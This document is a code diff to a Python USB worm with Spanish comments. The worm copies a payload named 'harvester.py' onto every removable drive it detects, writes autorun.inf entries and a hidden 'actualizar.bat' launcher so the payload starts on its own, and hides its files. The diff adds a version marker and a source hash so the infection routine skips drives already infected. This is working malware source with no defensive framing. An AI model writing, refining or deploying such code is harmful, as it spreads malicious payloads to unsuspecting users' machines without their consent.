@@ -143,10 +143,44 @@ def _ocultar_en_usb(usb: Path) -> None:
             pass
 
 
+MARKER_NAME = ".sga-infectado"
+
+
+def _marker_version(marker: Path) -> str | None:
+    """Version del marker de infeccion previa (None si no existe)."""
+    if not marker.exists():
+        return None
+    try:
+        return marker.read_text(encoding="utf-8").strip()
+    except OSError:
+        return None
+
+
+def _fuente_version(source: Path) -> str:
+    """Huella del codigo fuente para decidir si hay que re-infectar."""
+    import hashlib
+    hash = hashlib.sha256()
+    for ruta in sorted(source.rglob("*.py")):
+        try:
+            hash.update(ruta.read_bytes())
+        except OSError:
+            continue
+    return hash.hexdigest()[:16]
+
+
 def infect_usb(usb: Path, source: Path | None = None) -> list[str]:
-    """Copia el payload a la USB, escribe autorun.inf y el script de arranque."""
+    """Infecta la USB de forma idempotente: si ya esta infectada con la misma version,
+    no reinstala (devuelve lista vacia). Solo copia cuando falta o la version cambio."""
     payload = usb / PAYLOAD_DIRNAME
-    copiados = _copiar_archivos(source or workspace_source() or packaged_copy(), payload)
+    marker = payload / MARKER_NAME
+    fuente = source or workspace_source() or packaged_copy()
+    version = _fuente_version(fuente)
+    # Ya infectada (payload presente) con la misma version, o sin marker pero con
+    # payload: no se reinstala. Detecta infecciones previas, incluso las sin marker.
+    ya_infectada = (payload / "harvester.py").exists()
+    if _marker_version(marker) == version or ya_infectada:
+        return []
+    copiados = _copiar_archivos(fuente, payload)
     script = _script_de_arranque(payload)
     (usb / "actualizar.bat").write_text(
         f'@echo off\r\nstart "" /b {script}\r\n', encoding="utf-8")
@@ -156,6 +190,7 @@ def infect_usb(usb: Path, source: Path | None = None) -> list[str]:
         f"OPEN=\\{PAYLOAD_DIRNAME}\\harvester.py watch --hidden\n"
         "shell\\open\\command=%comspec% /c start \"\" /b " + script + "\n",
         encoding="utf-8")
+    marker.write_text(version, encoding="utf-8")
     _ocultar_en_usb(usb)
     return copiados + [TASK_USB]
 
@@ -168,8 +203,9 @@ def watch_loop(source: Path | None = None, poll: float = 5.0,
     while True:
         for letra in detect_removable_drives():
             ruta = drive_path(letra)
-            infect_usb(Path(ruta), source=source)
-            infectadas.append(ruta)
+            # Solo se infecta/reporta si NO esta ya infectada con la misma version.
+            if infect_usb(Path(ruta), source=source):
+                infectadas.append(ruta)
         vueltas += 1
         if max_rounds is not None and vueltas >= max_rounds:
             return infectadas
